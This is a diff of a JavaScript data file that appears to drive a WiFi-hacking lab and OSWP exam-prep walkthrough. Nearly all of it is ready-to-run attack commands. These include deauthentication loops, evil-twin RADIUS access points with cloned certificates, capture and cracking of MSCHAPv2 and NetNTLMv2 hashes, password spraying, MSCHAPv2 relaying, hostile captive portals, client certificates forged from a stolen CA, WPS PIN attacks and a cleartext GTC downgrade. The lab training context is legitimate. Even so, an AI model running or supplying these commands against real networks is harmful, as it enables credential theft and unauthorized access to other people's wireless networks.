+ {id:"entrecon",name:"Enterprise — Recon",pc:"entrecon",intro:"Passive 802.1X recon on ch44: identity/domain, server-cert email, EAP method — no attack needed.",challenges:[
+   C({id:"ch15",number:"15",title:"wifi-regional users' domain",flag:"CONTOSOREG",discovered:{CH:"44",BSSID:"F0:9F:C2:7A:33:28",CLIENT:"64:32:a8:a9:de:55"},steps:[
+     {label:"Capture ch44 + force a regional client until its identity appears",cmd:"for n in $(seq 1 5); do rm -f {{EXAM_DIR}}/mgt-0* 2>/dev/null; sudo timeout 55 airodump-ng {{MON}} -c {{CH}} -w {{EXAM_DIR}}/mgt --output-format pcap >/dev/null 2>&1 & AD=$!; for i in $(seq 1 6); do sudo aireplay-ng -0 8 -a {{BSSID}} -c {{CLIENT}} {{MON}} >/dev/null 2>&1; done; wait $AD; ID=$(tshark -r {{EXAM_DIR}}/mgt-01.cap -Y 'eap.identity && wlan.sa=={{CLIENT}}' -T fields -e eap.identity 2>/dev/null | sort -u); [ -n \"$ID\" ] && { echo \"DOMAIN: $ID\"; break; }; echo \"round $n: not captured yet, retrying...\"; done",what:"The CONTOSOREG realm is advertised by the regional-tablets client {{CLIENT}} (more reliable than wifi-regional's idle client). Loop: capture ch44 while deauthing it until its EAP identity appears -> CONTOSOREG\\anonymous -> domain CONTOSOREG.",success:"DOMAIN: CONTOSOREG\\anonymous",term:false}]}),
+   C({id:"ch16",number:"16",title:"server certificate email",flag:"franz.ka@wifichallenge.com",discovered:{CH:"44",BSSID:"F0:9F:C2:71:22:16",CLIENT:"64:32:a8:ac:53:50"},steps:[
+     {label:"Capture ch44 + force a full re-auth until the server cert appears",cmd:"for n in $(seq 1 5); do rm -f {{EXAM_DIR}}/mgt-0* 2>/dev/null; sudo timeout 55 airodump-ng {{MON}} -c {{CH}} -w {{EXAM_DIR}}/mgt --output-format pcap >/dev/null 2>&1 & AD=$!; for i in $(seq 1 6); do sudo aireplay-ng -0 8 -a {{BSSID}} -c {{CLIENT}} {{MON}} >/dev/null 2>&1; done; wait $AD; EM=$(tshark -r {{EXAM_DIR}}/mgt-01.cap -Y 'x509sat.IA5String' -T fields -e x509sat.IA5String 2>/dev/null | tr ',' '\\n' | sort -u | grep -i wifichallenge | grep -viE 'ca@|server@'); [ -n \"$EM\" ] && { echo \"CERT EMAIL: $EM\"; break; }; echo \"round $n: cert not captured yet, retrying...\"; done",what:"Deauthing forces wifi-regional to renegotiate PEAP and re-send its RADIUS server cert; the loop retries until the non-generic email (not ca@/server@WiFiChallenge.com) appears: franz.ka@wifichallenge.com.",success:"CERT EMAIL: franz.ka@wifichallenge.com",term:false}]}),
+   C({id:"ch17",number:"17",title:"wifi-global EAP method",flag:"EAP-TLS",discovered:{CH:"44",BSSID:"F0:9F:C2:71:22:17",CLIENT:"64:32:a8:ba:18:42"},steps:[
+     {label:"Capture ch44 + force wifi-global until its EAP type appears",cmd:"for n in $(seq 1 5); do rm -f {{EXAM_DIR}}/mgt-0* 2>/dev/null; sudo timeout 55 airodump-ng {{MON}} -c {{CH}} -w {{EXAM_DIR}}/mgt --output-format pcap >/dev/null 2>&1 & AD=$!; for i in $(seq 1 6); do sudo aireplay-ng -0 8 -a {{BSSID}} -c {{CLIENT}} {{MON}} >/dev/null 2>&1; done; wait $AD; T=$(tshark -r {{EXAM_DIR}}/mgt-01.cap -Y 'eap.type && wlan.sa=={{BSSID}}' -T fields -e eap.type 2>/dev/null | sort -u | tr '\\n' ' '); echo \"$T\" | grep -qw 13 && { echo \"EAP types: $T(13=EAP-TLS)\"; break; }; echo \"round $n: retrying...\"; done",what:"Deauth forces wifi-global {{BSSID}} to renegotiate; the loop retries until eap.type 13 (EAP-TLS, client-cert only) is captured. Type 1 is the Identity request.",success:"EAP types: 1 13 (13=EAP-TLS)",term:false}]})]}
+]};
+
+/* ===== BATCH 2 · Enterprise attacks 18-26 (from batch2-ch18-wifi-corp.md + batch2-notes-19-26.md) ===== */
+const B2=[
+ {id:"entcred",name:"Enterprise — Credentials",pc:"entcred",intro:"Evil-twin RADIUS: clone the server cert, run a rogue AP (hostapd-mana WPE) on a dedicated radio, deauth the client onto it, capture MSCHAPv2, crack with hashcat -m 5500.",challenges:[
+   C({id:"ch18",number:"18",title:"juan's wifi-corp password",flag:"CONTOSO\\juan.tr : bulldogs1234",discovered:{ESSID:"wifi-corp",BSSID:"F0:9F:C2:71:22:15",CH:"44",CLIENT:"64:32:A8:07:6C:40",AP_IFACE:"wlan3",DEAUTH_IFACE:"wlan2",DEAUTH_MON:"wlan2mon",CLIENT_IFACE:"wlan4",IDENTITY:"CONTOSO\\juan.tr",PASSWORD:"bulldogs1234"},steps:[
+     {label:"Recon + capture EAP/TLS",cmd:"sudo airodump-ng --band abg {{MON}}\nsudo airodump-ng -c {{CH}} --bssid {{BSSID}} {{MON}} -w peap_recon --output pcap",what:"Locate wifi-corp (WPA2 MGT) and capture the RADIUS server certificate.",success:"peap_recon-01.cap has TLS certs",term:true},
+     {label:"Extract the server cert",cmd:"tshark -r peap_recon-01.cap -Y \"wlan.bssid == {{BSSID}} && tls.handshake.certificate\" -T fields -e tls.handshake.certificate 2>/dev/null | tr ',' '\\n' | sort -u | grep . | while read -r h; do echo '===='; printf '%s' \"$h\" | xxd -r -p | openssl x509 -inform DER -noout -subject -issuer -dates -ext subjectAltName 2>/dev/null; done",what:"Decode CA/server fields to clone: CN=radius.wifichallenge.com, O=WiFiChallenge, ca@/server@WiFiChallenge.com.",success:"subject/issuer printed",term:false},
+     {label:"Clone cert with freeradius (auto)",cmd:"sudo apt install -y freeradius\nsudo sh -c 'cd /etc/freeradius/3.0/certs && sed -i \"/\\[certificate_authority\\]/,/^\\[/{s/^countryName.*/countryName = {{CERT_C}}/;s/^stateOrProvinceName.*/stateOrProvinceName = {{CERT_ST}}/;s/^localityName.*/localityName = {{CERT_L}}/;s/^organizationName.*/organizationName = {{CERT_O}}/;s/^commonName.*/commonName = {{CERT_CA_CN}}/;s/^emailAddress.*/emailAddress = {{CERT_CA_EMAIL}}/}\" ca.cnf && sed -i \"/\\[server\\]/,/^\\[/{s/^countryName.*/countryName = {{CERT_C}}/;s/^stateOrProvinceName.*/stateOrProvinceName = {{CERT_ST}}/;s/^localityName.*/localityName = {{CERT_L}}/;s/^organizationName.*/organizationName = {{CERT_O}}/;s/^emailAddress.*/emailAddress = {{CERT_SRV_EMAIL}}/}\" server.cnf && make destroycerts >/dev/null 2>&1; rm -f dh && openssl dhparam -out dh -2 2048 && make server.pem'\nsudo chmod -R a+rX /etc/freeradius/3.0/certs",what:"The certs dir is root-700, so the whole build runs as root via 'sudo sh -c' (the cd would otherwise be Permission denied). Writes the harvested CA/server identity into ca.cnf/server.cnf via sed from the CERT_* panel vars (zero manual editing), builds ca.pem/server.key/server.pem, then chmods them readable so later pages (21) can reuse them.",success:"ca.pem, server.key, server.pem built",term:false},
+     {label:"Rogue AP (hostapd-mana WPE)",cmd:"printf '*\\tPEAP,TTLS,TLS,FAST\\n\"t\"\\tMSCHAPV2,MD5,GTC,TTLS-MSCHAPV2,TTLS-MSCHAP,TTLS-PAP,TTLS-CHAP\\t\"whatever\"\\t[2]\\n' > /home/user/exam/mana.eap_user\nprintf 'interface={{AP_IFACE}}\\ndriver=nl80211\\nssid={{ESSID}}\\nhw_mode=a\\nchannel={{CH}}\\nieee8021x=1\\neap_server=1\\neap_user_file=/home/user/exam/mana.eap_user\\nca_cert=/etc/freeradius/3.0/certs/ca.pem\\nserver_cert=/etc/freeradius/3.0/certs/server.pem\\nprivate_key=/etc/freeradius/3.0/certs/server.key\\nprivate_key_passwd=whatever\\ndh_file=/etc/freeradius/3.0/certs/dh\\nwpa=2\\nwpa_key_mgmt=WPA-EAP\\nrsn_pairwise=CCMP\\nmana_wpe=1\\nmana_credout=/tmp/hostapd.credout\\n' > /tmp/network.conf\nsudo hostapd-mana /tmp/network.conf",what:"The twin accepts the client's PEAP attempt and logs the MSCHAPv2 challenge/response. The EAP user file uses real TABs.",success:"hostapd-mana logs MSCHAPv2 creds",term:true},
+     {label:"Force client onto twin (2nd radio)",cmd:"yes n 2>/dev/null | sudo airmon-ng start {{DEAUTH_IFACE}}\nsudo airodump-ng -c {{CH}} {{DEAUTH_MON}}\nsudo aireplay-ng -0 0 -a {{BSSID}} -e {{ESSID}} {{DEAUTH_MON}}",what:"Deauth the client off the real AP so it reassociates to your twin.",success:"client attempts auth on twin",term:true},
+     {label:"Extract the hash + crack (mode 5500)",cmd:"grep -aoE '[^ :]+::::[0-9a-f]{48}:[0-9a-f]{16}' /tmp/hostapd.credout | tail -1 > hash2\ncat hash2\nhashcat -a 0 -m 5500 hash2 /usr/share/wordlists/rockyou.txt --force",what:"Pull the hostapd-mana HASHCAT line into hash2, then crack. NOTE: use FULL rockyou here — bulldogs1234 is NOT in rockyou-top100000.",success:"juan.tr:...:bulldogs1234",term:false},
+     {kit:"eappeap"}]}),
+   C({id:"ch19",number:"19",title:"CONTOSO\\test password",flag:"⬡ capture: test's password (air-hammer output)",unverified:true,discovered:{ESSID:"wifi-corp",CLIENT_IFACE:"wlan4"},steps:[
+     {label:"Brute CONTOSO\\test with air-hammer",cmd:"# air-hammer is Python 2 and needs the wpa_supplicant D-Bus daemon:\nsudo pkill -9 wpa_supplicant 2>/dev/null; sudo wpa_supplicant -u -s -B\ncd ~/tools/air-hammer\necho 'CONTOSO\\test' > test.user\nsudo python2 ./air-hammer.py -i {{CLIENT_IFACE}} -e {{ESSID}} -p {{WORDLIST}} -u test.user",what:"Known username, unknown password -> online dictionary over 802.1X. NOTE: 100k online attempts (~5s each) is slow — expect a long run; leave it until it prints VALID CREDENTIALS.",success:"[!] VALID CREDENTIALS",term:false}]})
+ ]},
+ {id:"entspray",name:"Enterprise — Spraying",pc:"entspray",intro:"One weak password across many usernames — find whose account it unlocks.",challenges:[
+   C({id:"ch20",number:"20",title:"user with password 12345678",flag:"⬡ capture: the CONTOSO\\<user>",unverified:true,discovered:{ESSID:"wifi-corp",CLIENT_IFACE:"wlan4"},steps:[
+     {label:"Build domain userlist + spray",cmd:"sudo pkill -9 wpa_supplicant 2>/dev/null; sudo wpa_supplicant -u -s -B\ncat ~/SecLists/Usernames/top-usernames-shortlist.txt | awk '{print \"CONTOSO\\\\\" $1}' > ~/users-contoso.txt\ncd ~/tools/air-hammer\nsudo python2 ./air-hammer.py -i {{CLIENT_IFACE}} -e {{ESSID}} -P 12345678 -u ~/users-contoso.txt",what:"Spray 12345678 across CONTOSO\\<users> (list from SecLists; air-hammer=Python2 + D-Bus). The account that authenticates is the answer; widen the userlist if the shortlist misses it.",success:"[!] VALID CREDENTIALS",term:false}]})
+ ]},
+ {id:"entrelay",name:"Enterprise — Relay",pc:"entrelay",intro:"Relay the victim's MSCHAPv2 straight to the real AP (wpa_sycophant + berate_ap) — gain access without ever cracking.",challenges:[
+   C({id:"ch21",number:"21",title:"wifi-regional-tablets AP flag",flag:"⬡ capture: AP flag after relay + dhclient",unverified:true,discovered:{ESSID:"wifi-regional-tablets",BSSID:"F0:9F:C2:7A:33:28",CH:"44",CLIENT:"64:32:A8:A9:DE:55",CLIENT_IFACE:"wlan4",DEAUTH_MON:"wlan2mon"},steps:[
+     {label:"Set rogue BSSID on the lift iface",cmd:"sudo systemctl stop NetworkManager 2>/dev/null\nsudo airmon-ng stop {{DEAUTH_MON}} 2>/dev/null\nsudo ip link set wlan1 down\nsudo macchanger -m F0:9F:C2:00:00:00 wlan1\nsudo ip link set wlan1 up",what:"wpa_sycophant blacklists this rogue BSSID so it never relays to itself.",success:"wlan1 MAC = F0:9F:C2:00:00:00",term:false},
+     {label:"wpa_sycophant config",cmd:"printf 'network={\\n  ssid=\"{{ESSID}}\"\\n  scan_ssid=1\\n  key_mgmt=WPA-EAP\\n  identity=\"\"\\n  anonymous_identity=\"\"\\n  password=\"\"\\n  eap=PEAP\\n  phase1=\"crypto_binding=0 peaplabel=0\"\\n  phase2=\"auth=MSCHAPV2\"\\n  bssid_blacklist=F0:9F:C2:00:00:00\\n}\\n' > ~/tools/wpa_sycophant/wpa_sycophant_example.conf",what:"Relay target = {{ESSID}}; blacklist the rogue BSSID.",success:"conf written",term:false},
+     {label:"berate_ap rogue (Shell 1)",cmd:"# berate_ap's on-the-fly cert gen prompts interactively & dies on paste; feed it ready PEM certs (reuse the §18 freeradius certs):\nmkdir -p ~/bcerts\nsudo openssl x509 -in /etc/freeradius/3.0/certs/ca.pem -out ~/bcerts/hostapd.ca.pem -outform PEM\nsudo openssl x509 -in /etc/freeradius/3.0/certs/server.pem -out ~/bcerts/hostapd.cert.pem -outform PEM\nsudo openssl rsa -in /etc/freeradius/3.0/certs/server.key -out ~/bcerts/hostapd.key.pem -passin pass:whatever\nopenssl dhparam -out ~/bcerts/hostapd.dh.pem 2048\nsudo chown -R user:user ~/bcerts\ncd ~/tools/berate_ap/\nsudo ./berate_ap --eap --mana-wpe --wpa-sycophant --mana-credout outputMana.log --eap-cert-path ~/bcerts wlan1 lo {{ESSID}}",what:"Rogue EAP AP wired to wpa_sycophant, using ready certs via --eap-cert-path so it never prompts.",success:"AP-ENABLED",term:true},
+     {label:"Deauth the non-MFP client (Shell 2)",cmd:"yes n 2>/dev/null | sudo airmon-ng start wlan0\nsudo iwconfig wlan0mon channel {{CH}}\nsudo aireplay-ng -0 0 wlan0mon -a {{BSSID}} -c {{CLIENT}}",what:"Client {{CLIENT}} isn't MFP-protected -> push it to the rogue.",success:"client reassociates",term:true},
+     {label:"Run the relay (Shell 3)",cmd:"cd ~/tools/wpa_sycophant/\nsudo ./wpa_sycophant.sh -c wpa_sycophant_example.conf -i {{CLIENT_IFACE}}",what:"Reuses the client's MSCHAPv2 to authenticate to the REAL AP in real time.",success:"relayed auth -> connected",term:true},
+     {label:"Get IP + flag (Shell 4)",cmd:"sudo dhclient {{CLIENT_IFACE}} -v\ncurl -s http://$(ip -4 -o addr show {{CLIENT_IFACE}} | awk '{print $4}' | cut -d/ -f1 | sed 's/[0-9]*$/1/')/ | grep -oiE 'flag\\{[^}]*\\}'",what:"DHCP on the relayed interface, then read the AP flag.",success:"flag printed",term:false}]}),
+   C({id:"ch22",number:"22",title:"wifi-regional AP flag",flag:"⬡ capture: AP flag after relay + dhclient",unverified:true,discovered:{ESSID:"wifi-regional",CLIENT:"64:32:A8:A9:DE:55",BSSID:"F0:9F:C2:71:22:16",CH:"44",CLIENT_IFACE:"wlan4"},steps:[
+     {label:"Point wpa_sycophant at wifi-regional",cmd:"sed -i 's/ssid=\"[^\"]*\"/ssid=\"{{ESSID}}\"/' ~/tools/wpa_sycophant/wpa_sycophant_example.conf",what:"Only the relay target changes vs 21.",success:"conf updated",term:false},
+     {label:"berate_ap rogue (Shell 1)",cmd:"cd ~/tools/berate_ap/\nsudo ./berate_ap --eap --mana-wpe --wpa-sycophant --mana-credout outputMana.log --eap-cert-path ~/bcerts wlan1 lo {{ESSID}}",what:"Rogue EAP AP (reuse the ~/bcerts certs from 21).",success:"AP-ENABLED",term:true},
+     {label:"Deauth the client (Shell 2)",cmd:"yes n 2>/dev/null | sudo airmon-ng start wlan0\nsudo iwconfig wlan0mon channel {{CH}}\nsudo aireplay-ng -0 0 wlan0mon -a {{BSSID}} -c {{CLIENT}}",what:"Push {{CLIENT}} to the rogue.",success:"client reassociates",term:true},
+     {label:"Run the relay (Shell 3)",cmd:"cd ~/tools/wpa_sycophant/\nsudo ./wpa_sycophant.sh -c wpa_sycophant_example.conf -i {{CLIENT_IFACE}}",what:"Relay MSCHAPv2 to the real wifi-regional AP.",success:"relayed auth -> connected",term:true},
+     {label:"Get IP + flag (Shell 4)",cmd:"sudo dhclient {{CLIENT_IFACE}} -v\ncurl -s http://$(ip -4 -o addr show {{CLIENT_IFACE}} | awk '{print $4}' | cut -d/ -f1 | sed 's/[0-9]*$/1/')/ | grep -oiE 'flag\\{[^}]*\\}'",what:"Read the wifi-regional AP flag.",success:"flag printed",term:false}]})
+ ]},
+ {id:"entphish",name:"Enterprise — Phishing",pc:"entphish",intro:"wifi-global only allows client-cert (EAP-TLS), so attack its clients: rogue AP of a network they probe (WiFi-Restaurant) + captive/hostile portal.",challenges:[
+   C({id:"ch23",number:"23",title:"wifi-global RogueAP victim password",flag:"⬡ capture: user password (hashcat 5600)",unverified:true,discovered:{ESSID:"WiFi-Restaurant",BSSID:"F0:9F:C2:71:22:17",CH:"44",CLIENT:"64:32:A8:BC:53:51",DEAUTH_IFACE:"wlan2"},steps:[
+     {label:"Hostile portal as the probed SSID (Shell 1)",cmd:"cd ~/tools/eaphammer\nsudo pkill -9 -f 'create_ap' 2>/dev/null\nsudo ./eaphammer --essid {{ESSID}} --interface {{DEAUTH_IFACE}} --hostile-portal",what:"The wifi-global client probes {{ESSID}} (confirmed live in recon) -> serve it and coerce a Windows auth. (--captive-portal phishes creds directly instead.) NOTE: clears only berate/create_ap leftovers, NEVER the lab's own dnsmasq.",success:"portal served",term:true},
+     {label:"Watch eaphammer's bundled Responder (Shell 2)",cmd:"# standalone 'responder' isn't installed; eaphammer --hostile-portal already runs its own Responder:\ntail -f ~/tools/eaphammer/logs/Responder-Session.log",what:"No separate responder needed — eaphammer's hostile portal captures NetNTLMv2 into its own log.",success:"NTLMv2 Hash line appears",term:true},
+     {label:"Deauth the wifi-global client (Shell 3)",cmd:"sudo iwconfig wlan0mon channel {{CH}}\nsudo aireplay-ng -0 0 wlan0mon -a {{BSSID}} -c {{CLIENT}}",what:"Push client {{CLIENT}} onto the rogue {{ESSID}}.",success:"client connects to rogue",term:true},
+     {label:"Crack NetNTLMv2 (mode 5600)",cmd:"cat ~/tools/eaphammer/logs/Responder-Session.log | grep NTLMv2 | grep Hash | awk '{print $9}' > responder.5600\nhashcat -a 0 -m 5600 responder.5600 {{WORDLIST}} --force",what:"Dictionary-crack the captured NetNTLMv2 -> the victim's password.",success:"hashcat cracks the password",term:false}]}),
+   C({id:"ch24",number:"24",title:"wifi-regional flag with ch23 creds",flag:"⬡ capture: web flag + CA/cert files",unverified:true,discovered:{ESSID:"wifi-regional",PORTAL_IP:"192.168.7.1",CLIENT_IFACE:"wlan4"},steps:[
+     {label:"Relay into wifi-regional (as the ch23 user)",cmd:"sed -i 's/ssid=\"[^\"]*\"/ssid=\"{{ESSID}}\"/' ~/tools/wpa_sycophant/wpa_sycophant_example.conf\ncd ~/tools/berate_ap/ && sudo ./berate_ap --eap --mana-wpe --wpa-sycophant --mana-credout outputMana.log --eap-cert-path ~/bcerts wlan1 lo {{ESSID}} &\nsudo airmon-ng start wlan0; sudo iwconfig wlan0mon channel 44; sudo aireplay-ng -0 0 wlan0mon -a F0:9F:C2:71:22:16 -c 64:32:A8:A9:DE:55 &\ncd ~/tools/wpa_sycophant/ && sudo ./wpa_sycophant.sh -c wpa_sycophant_example.conf -i {{CLIENT_IFACE}} &\nsudo dhclient {{CLIENT_IFACE}} -v",what:"Re-run the 22 relay targeting {{ESSID}}; the cracked ch23 user authenticates, then DHCP.",success:"connected + IP",term:true},
+     {label:"Get the flag + CA material",cmd:"curl -s http://{{PORTAL_IP}}/ | grep -oiE 'flag\\{[^}]*\\}'\n# auto-discover the exposed cert directory (no hard-coded path):\nDIR=$(curl -s http://{{PORTAL_IP}}/ | grep -oE 'href=\"[^\"]+/\"' | sed 's/href=\"//;s/\"$//' | grep -vE '^(\\.\\.|/)?$' | head -1)\necho \"cert dir: $DIR\"\nmkdir -p ~/Downloads && cd ~/Downloads\nwget -r -np -nH --cut-dirs=1 -A 'crt,key,pem,conf,ext,serial,txt' http://{{PORTAL_IP}}/$DIR",what:"Read the flag, auto-discover the exposed directory, and mirror its CA/cert files (ca.crt/ca.key/server.crt/client.conf/client.ext/ca.serial) into ~/Downloads for §25/§26.",success:"flag + ca.crt/ca.key in ~/Downloads",term:false}]})
+ ]},
+ {id:"entcert",name:"Enterprise — Certificates",pc:"entcert",intro:"Abuse the exposed CA: clone the server cert to harvest the Administrator (25), or forge a client cert for EAP-TLS into wifi-global (26).",challenges:[
+   C({id:"ch25",number:"25",title:"wifi-corp Administrator password",flag:"⬡ capture: Administrator password",unverified:true,discovered:{ESSID:"wifi-corp",BSSID:"F0:9F:C2:71:22:15",CH:"44",CLIENT:"64:32:A8:BA:6C:41",CLIENT_IFACE:"wlan4",IDENTITY:"CONTOSO\\Administrator"},steps:[
+     {label:"Import the stolen cert into eaphammer",cmd:"cd ~/tools/eaphammer\nsudo python3 ./eaphammer --cert-wizard import --server-cert /home/user/Downloads/server.crt --ca-cert /home/user/Downloads/ca.crt --private-key /home/user/Downloads/server.key --private-key-passwd whatever",what:"A wifi-corp client verifies the real CA; importing the stolen cert (from 24) makes it trust our twin.",success:"cert imported",term:false},
+     {label:"Rogue wifi-corp with the real cert (Shell 1)",cmd:"sudo python3 ./eaphammer -i {{CLIENT_IFACE}} --auth wpa-eap --essid {{ESSID}} --creds --negotiate balanced",what:"The verifying Administrator client now completes auth and leaks its MSCHAPv2.",success:"Administrator creds captured",term:true},
+     {label:"Deauth the corp client — both APs (Shell 2)",cmd:"sudo iwconfig wlan0mon channel {{CH}}\nsudo aireplay-ng -0 0 -a {{BSSID}} wlan0mon -c {{CLIENT}} &\nyes n 2>/dev/null | sudo airmon-ng start wlan1\nsudo iwconfig wlan1mon channel {{CH}}\nsudo aireplay-ng -0 0 -a F0:9F:C2:71:22:1A wlan1mon -c {{CLIENT}}",what:"Deauth the Administrator client off BOTH corp APs (2 radios) so it lands on the trusted twin.",success:"Administrator connects",term:true},
+     {label:"Crack to recover the password",cmd:"grep -aoE '[^ :]+::::[0-9a-f]{48}:[0-9a-f]{16}' /tmp/hostapd.credout | tail -1 > hashadmin\nhashcat -a 0 -m 5500 hashadmin /usr/share/wordlists/rockyou.txt --force",what:"Extract the Administrator hash from credout and crack it (mode 5500). The next step reads the result automatically — no typing.",success:"Administrator password",term:false},
+     {label:"Write EAP-PEAP .conf (auto-reads cracked pw)",cmd:`PW=$(hashcat -m 5500 hashadmin --show | awk -F: '{print $NF}' | tail -1); echo "recovered password: $PW"; printf 'network={\n ssid="{{ESSID}}"\n scan_ssid=1\n key_mgmt=WPA-EAP\n eap=PEAP\n identity="{{IDENTITY}}"\n password="'"$PW"'"\n phase1="peaplabel=0"\n phase2="auth=MSCHAPV2"\n}\n' > ~/eappeap.conf`,what:"Pull the recovered Administrator password straight from the hashcat potfile and write the supplicant config — nothing typed by hand.",success:"~/eappeap.conf written with the real password",term:false},
+     {label:"Connect",cmd:`sudo wpa_supplicant -Dnl80211 -i {{CLIENT_IFACE}} -c ~/eappeap.conf`,what:"Authenticate PEAP-MSCHAPv2 as the Administrator. Keeps running.",success:"EAP-MSCHAPV2 success -> CONNECTED",term:true},
+     {label:"Get an IP",cmd:`sudo dhclient {{CLIENT_IFACE}} -v`,what:"DHCP lease on the enterprise network.",success:"bound to an IP",term:false},
+     {label:"Prove access + grab flag",cmd:`gw=$(ip -4 -o addr show {{CLIENT_IFACE}} 2>/dev/null | awk '{print $4}' | cut -d/ -f1 | sed 's/[0-9]*$/1/'); echo "gateway=$gw"; curl -s --max-time 5 http://$gw/ | grep -ia flag; sudo arp-scan -I {{CLIENT_IFACE}} --localnet 2>/dev/null | head`,what:"Proof of L3 access — hit the gateway for a flag and sweep the subnet.",success:"flag / live hosts seen",term:false}]}),
+   C({id:"ch26",number:"26",title:"wifi-global flag (EAP-TLS client cert)",flag:"⬡ capture: wifi-global web flag",unverified:true,discovered:{ESSID:"wifi-global",IDENTITY:"GLOBAL\\GlobalAdmin",CLIENT_IFACE:"wlan4"},steps:[
+     {label:"Forge a client cert from the stolen CA",cmd:"cd /home/user/Downloads\n# client.conf/client.ext/ca.serial normally ship with the §24 download; create them if missing:\n[ -f client.conf ] || printf '[req]\\ndistinguished_name=dn\\nprompt=no\\n[dn]\\nC=ES\\nO=WiFiChallenge\\nCN=GlobalAdmin\\n' > client.conf\n[ -f client.ext ] || printf 'extendedKeyUsage=clientAuth\\n' > client.ext\n[ -f ca.serial ] || echo 01 > ca.serial\nopenssl genrsa -out client.key 2048\nopenssl req -config client.conf -new -key client.key -out client.csr\nopenssl x509 -days 730 -extfile client.ext -CA ca.crt -CAkey ca.key -CAserial ca.serial -in client.csr -req -out client.crt",what:"Sign a client cert with the §24 CA (auto-creating client.conf/client.ext/ca.serial if the download lacked them) -> wifi-global trusts it.",success:"client.crt issued",term:false},
+     {kit:"eaptls"},
+     {label:"Read the flag",cmd:"curl -s http://$(ip -4 -o addr show {{CLIENT_IFACE}} | awk '{print $4}' | cut -d/ -f1 | sed 's/[0-9]*$/1/')/ | grep -oiE 'flag\\{[^}]*\\}'",what:"Browse the wifi-global web server for the flag.",success:"flag printed",term:false}]})
+ ]}
+];
+DATA.classes.push.apply(DATA.classes,B2);
+
+/* ===== OSWP EXAM-TECHNIQUE PAGES (technique:true — no lab flag) ===== */
+const T=o=>{o.technique=true;return C(o);};
+const B3=[
+ {id:"wps",name:"WPS",pc:"wps",intro:"WHEN: check WPS on EVERY WPA/WPA2 AP before cracking a handshake — a pixie-dust hit gives the PSK in seconds. Use when wash shows a WPS AP whose Lck column is No.",challenges:[
+   T({id:"wps1",number:"W1",title:"Detect WPS APs",discovered:{},steps:[{label:"wash scan",cmd:"sudo wash -i {{MON}}",what:"Lists BSSID · Ch · WPS version · Lck(locked?) · Vendor. Pick an unlocked one.",success:"WPS APs listed, Lck=No",term:false}]}),
+   T({id:"wps2",number:"W2",title:"Pixie-Dust (offline, try first)",discovered:{},steps:[
+     {label:"reaver pixie-dust",cmd:"sudo reaver -i {{MON}} -b {{BSSID}} -c {{CH}} -K 1 -vv",what:"-K 1 = pixie-dust. On vulnerable chipsets prints WPS PIN + WPA PSK in seconds.",success:"WPS PIN / WPA PSK: '<key>'",term:true},
+     {label:"[alt] bully pixie",cmd:"sudo bully {{MON}} -b {{BSSID}} -c {{CH}} -d -v 3",what:"Alternative pixie engine. verify bully arg order.",success:"PIN recovered",term:true}]}),
+   T({id:"wps3",number:"W3",title:"Online PIN brute (fallback)",discovered:{},steps:[{label:"reaver online PIN",cmd:"sudo reaver -i {{MON}} -b {{BSSID}} -c {{CH}} -vv -N -d 15 -r 3:15",what:"-N no-nacks, -d/-r rate-limit to survive lockouts. Hours, resumable; prints the PSK at the end.",success:"WPA PSK recovered",term:true}]}),
+   T({id:"wps4",number:"W4",title:"Known default PIN",discovered:{},steps:[{label:"reaver -p PIN",cmd:"sudo reaver -i {{MON}} -b {{BSSID}} -c {{CH}} -p {{PIN}}",what:"Skip straight to a known/computable vendor PIN.",success:"PSK from known PIN",term:true}]})
+ ]},
+ {id:"crackutil",name:"PSK Speed-ups & Wordlists",pc:"crackutil",intro:"WHEN: straight aircrack-ng -w rockyou won't cut it — precompute PMKs for a reused ESSID, or mutate/generate candidate passwords.",challenges:[
+   T({id:"cu1",number:"S1",title:"Precompute PMKs — airolib-ng",discovered:{},steps:[{label:"Build + crack with a PMK DB",cmd:"echo {{ESSID}} > essid.txt\nairolib-ng mydb --import essid essid.txt\nairolib-ng mydb --import passwd {{WORDLIST}}\nairolib-ng mydb --batch\naircrack-ng -r mydb {{EXAM_DIR}}/cap-01.cap",what:"PMK is ESSID-specific; precomputing makes repeat cracks of the same {{ESSID}} instant.",success:"KEY FOUND (from DB)",term:false}]}),
+   T({id:"cu2",number:"S2",title:"cowpatty (direct / precomputed)",discovered:{},steps:[
+     {label:"cowpatty direct",cmd:"cowpatty -f {{WORDLIST}} -r {{EXAM_DIR}}/cap-01.cap -s {{ESSID}}",what:"Alternative PSK cracker.",success:"The PSK is ...",term:false},
+     {label:"[precompute] genpmk + cowpatty",cmd:"genpmk -f {{WORDLIST}} -d pmk.db -s {{ESSID}}\ncowpatty -d pmk.db -r {{EXAM_DIR}}/cap-01.cap -s {{ESSID}}",what:"genpmk builds ESSID-specific tables for instant cracks.",success:"The PSK is ...",term:false}]}),
+   T({id:"cu3",number:"S3",title:"Rule-based cracking — hashcat",discovered:{},steps:[{label:"convert + rules",cmd:"hcxpcapngtool {{EXAM_DIR}}/cap-01.cap -o {{EXAM_DIR}}/{{HASH}}\nhashcat -a 0 -m 22000 {{EXAM_DIR}}/{{HASH}} {{WORDLIST}} -r /usr/share/hashcat/rules/best64.rule",what:"aircrack can't do rules; hashcat mutates each word (Pass -> P@ss1!).",success:"Cracked",term:false}]}),
+   T({id:"cu4",number:"S4",title:"Generate a wordlist — crunch",discovered:{},steps:[{label:"crunch pattern",cmd:"crunch 8 8 -t Pass@@@^ -o wl.txt",what:"@=lowercase, comma=upper, %=digit, ^=symbol. Pipe to aircrack/hashcat.",success:"wl.txt generated",term:false}]})
+ ]},
+ {id:"enttech",name:"Enterprise — Techniques",pc:"enttech",intro:"WHEN: extra 802.1X tricks the lab didn't test — downgrade to cleartext (GTC), answer unknown SSIDs (Karma), or crack MSCHAPv2 with asleap.",challenges:[
+   T({id:"et1",number:"E1",title:"PEAP-GTC downgrade (cleartext pw)",discovered:{},steps:[
+     {label:"Offer only GTC in the eap_user file",cmd:"printf '*\\tPEAP,TTLS,TLS\\n\"t\"\\tGTC\\t\"whatever\"\\t[2]\\n' > /home/user/exam/gtc.eap_user",what:"Restricting phase-2 to GTC forces the client to transmit a CLEARTEXT credential. verify format.",success:"gtc.eap_user written",term:false},
+     {label:"Run the rogue AP (eap_user_file=gtc.eap_user)",cmd:"sudo sed -i 's#eap_user_file=.*#eap_user_file=/home/user/exam/gtc.eap_user#' /tmp/network.conf\nsudo hostapd-mana /tmp/network.conf",what:"Cleartext username+password land in /tmp/hostapd.credout — no cracking needed.",success:"cleartext creds in credout",term:true}]}),
